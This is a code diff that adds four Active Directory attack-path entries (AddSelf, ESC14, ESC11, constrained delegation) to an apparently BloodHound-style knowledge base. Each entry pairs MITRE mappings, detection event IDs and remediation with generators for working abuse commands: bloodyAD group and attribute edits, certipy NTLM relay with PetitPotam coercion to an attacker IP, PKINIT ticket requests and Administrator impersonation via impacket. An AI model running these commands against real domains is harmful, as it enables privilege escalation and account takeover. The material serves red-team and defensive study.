@@ -686,6 +686,64 @@ export const EDGE_INTEL = {
     opsec: "Cross-forest TGS requests carrying injected RID >= 1000 SIDHistory values across the trust boundary.",
     remediation: "Enable SID filtering (Set-ADTrust -SIDFilteringQuarantined Enabled) and disable TREAT_AS_EXTERNAL.",
     references: ["MITRE ATT&CK T1484.002"]
+  },
+
+  AddSelf: {
+    category: "ACL Abuse",
+    mitre: "T1098 (Account Manipulation)",
+    summary: "Principal holds ADS_RIGHT_DS_SELF (Self-Membership) on the target AD group, allowing it to add itself directly to the group.",
+    linuxAbuse: ({ srcSam, tgtName, dom, dc }) => {
+      const grp = stripDomain(tgtName);
+      return `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' add groupMember '${grp}' '${srcSam}'\n` +
+        `net rpc group addmem '${grp}' '${srcSam}' -U '${dom}/${srcSam}%<pass>' -S ${dc}`;
+    },
+    windowsAbuse: ({ srcSam, tgtName }) =>
+      `Add-DomainGroupMember -Identity '${stripDomain(tgtName)}' -Members '${srcSam}'`,
+    opsec: "Generates Group Membership Change Event ID 4728 / 4732 (Security-Enabled Global/Universal/Local Group).",
+    remediation: "Remove Self-Membership ACEs for untrusted principals on security groups.",
+    references: ["BloodHound CE Edge: AddSelf"]
+  },
+
+  WriteAltSecurityIdentities: {
+    category: "ADCS Escalation",
+    mitre: "T1649 (Steal or Forge Authentication Certificates / ESC14)",
+    summary: "Principal can modify altSecurityIdentities on the target user/computer (ESC14), letting an attacker map an attacker-controlled certificate directly to the victim account.",
+    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
+      `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' set object '${stripDomain(tgtName)}' altSecurityIdentities -v 'X509:<I>DC=...,CN=<CA><SR><reversed_serial>'\n` +
+      `gettgtpkinit.py -cert-pfx attacker.pfx '${dom}/${stripDomain(tgtName)}' tgt.ccache`,
+    windowsAbuse: ({ tgtName }) =>
+      `Set-ADUser -Identity '${stripDomain(tgtName)}' -Add @{altSecurityIdentities='X509:<I>...<SR>...'}`,
+    opsec: "Logs Directory Service Changes Event ID 5136 modifying altSecurityIdentities plus Kerberos PKINIT Event ID 4768.",
+    remediation: "Restrict WriteProperty(altSecurityIdentities) on user and computer objects and enforce StrongCertificateBindingEnforcement=2.",
+    references: ["SpecterOps ADCS ESC14", "MITRE ATT&CK T1649"]
+  },
+
+  ESC11: {
+    category: "ADCS Escalation",
+    mitre: "T1649 (ADCS ICPR RPC Relay)",
+    summary: "Enterprise CA ICPR RPC interface does not enforce IF_ENFORCEENCRYPTICERTREQUEST, enabling NTLM relay over MS-ICPR to enroll certificates on behalf of coerced hosts.",
+    linuxAbuse: ({ tgtName, dc }) =>
+      `certipy relay -target 'rpc://${dc}' -ca '${stripDomain(tgtName)}' -template DomainController\n` +
+      `petitpotam.py -u '<user>' -p '<pass>' <attacker_ip> <target_dc>`,
+    windowsAbuse: ({ tgtName }) =>
+      `# Audit InterfaceFlags on CA:\ncertutil -config "${stripDomain(tgtName)}" -getreg CA\\InterfaceFlags`,
+    opsec: "Coerced RPC authentication leaves CA certificate issuance logs (Event ID 4886/4887) and SMB/RPC coercion traffic.",
+    remediation: "Enable IF_ENFORCEENCRYPTICERTREQUEST (0x200) on CA Config\\InterfaceFlags and restart the CertSvc service.",
+    references: ["SpecterOps / Certipy ESC11", "MITRE ATT&CK T1649"]
+  },
+
+  SelfGrantDelegation: {
+    category: "Delegation",
+    mitre: "T1134 (S4U2Self / Constrained Delegation via Computer Control)",
+    summary: "Full control over a non-DC computer object allows configuring msDS-AllowedToDelegateTo and TRUSTED_TO_AUTH_FOR_DELEGATION (or RBCD), impersonating Administrator against DC SPNs.",
+    linuxAbuse: ({ srcSam, dom, dc }) =>
+      `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' set object '${srcSam}' msDS-AllowedToDelegateTo -v 'ldap/${dc}'\n` +
+      `impacket-getST -spn 'ldap/${dc}' -impersonate Administrator '${dom}/${srcSam}'`,
+    windowsAbuse: ({ srcSam, dc }) =>
+      `Set-ADComputer '${srcSam}' -PrincipalsAllowedToDelegateToAccount ... # or RBCD via Set-DomainRBCD`,
+    opsec: "Modifies computer UAC/delegation attributes (Event ID 4742 / 5136) followed by S4U2Self/S4U2Proxy TGS requests (Event ID 4769).",
+    remediation: "Revoke WriteDacl/WriteOwner/GenericAll/GenericWrite on computer objects from non-Tier-0 principals.",
+    references: ["BloodHound Constrained Delegation Abuse", "MITRE ATT&CK T1134"]
   }
 };
 
